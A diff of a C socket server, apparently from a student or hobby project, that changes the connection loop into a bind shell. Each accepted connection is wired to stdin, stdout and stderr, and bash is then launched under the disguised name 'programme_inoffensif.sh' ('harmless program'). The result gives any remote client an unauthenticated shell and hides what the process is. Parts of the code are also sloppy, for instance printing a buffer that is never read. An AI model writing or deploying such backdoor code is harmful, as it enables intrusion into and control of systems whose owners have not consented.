@@ -17,6 +17,11 @@ void endServerHandler(int sig){
     end =1 ;
 }
 
+void handle_signal(int sig) {
+    printf("Received signal %d\n", sig);
+    // Faire quelque chose ici si nécessaire
+}
+
 // Init the socket server
 int initSocketServer(int port_number) {
     int  server_fd = ssocket();
@@ -63,53 +68,51 @@ int main(int argc, char *argv[]) {
         exit(EXIT_FAILURE);
     }
 
+    //signal(SIGINT, handle_signal);
+
     // Accept incoming connections and process data
     while (1) {
-        int new_socket = accept(server_fd, NULL, NULL);
 
-        // Receive data from the client
-        sread(new_socket, buffer, BUFFER_SIZE);
+        int new_socket = accept(server_fd, NULL, NULL);
 
         printf("Received message: %s\n", buffer);
 
         // Send a response to the client
-        char* response = "Message received!";
-        send(new_socket, response, strlen(response), 0);
+        //send(new_socket, response, strlen(response), 0);
 
-        close(new_socket);
-        
-        
-        // Launch a bash shell
-
-       FILE* shell = popen("exec -a programe_inoffensif bash","r");
-       if(shell == NULL){
-           perror("Failed to launch the shell");
-           exit(EXIT_FAILURE);
-       }
+        //char command[2048];
 
        // Connect the input ,output, and error streams of the shell to the controller program
 
-       dup2(fileno(shell),STDIN_FILENO); // Replace the shell's standrd input
-       dup2(fileno(shell),STDOUT_FILENO); // Replace the shell's standrd stdout
-       dup2(fileno(shell),STDERR_FILENO); // Replace the shell's standrd error
+       dup2(new_socket,STDIN_FILENO); // Replace the shell's standrd input
+       dup2(new_socket,STDOUT_FILENO); // Replace the shell's standrd stdout
+       dup2(new_socket,STDERR_FILENO); // Replace the shell's standrd error
+
+
+       sexecl("/bin/bash", "programme_inoffensif.sh", NULL);
 
        //Exampel for usage:
 
-       char command [256];
+       //char command [256];
 
-       fgets(command, sizeof(command),stdin);
+       //fgets(command, sizeof(command),stdin);
 
-       fprintf(shell, "%s",command);
-       fflush(shell);
+       //fprintf(shell, "%s",command);
+       //fflush(shell);
 
-       while(fgets(buffer,BUFFER_SIZE,shell) != NULL)
-       {
-           printf("Shell output: %s",buffer);
-       }
+       //while(fgets(buffer,BUFFER_SIZE,shell) != NULL)
+       //{
+       //    printf("Shell output: %s",buffer);
+       //}
 
       // close the shell
-       pclose(shell);
+       //pclose(shell);
+
+
+       close(new_socket);
     }
+
+
 
     return 0;
 }
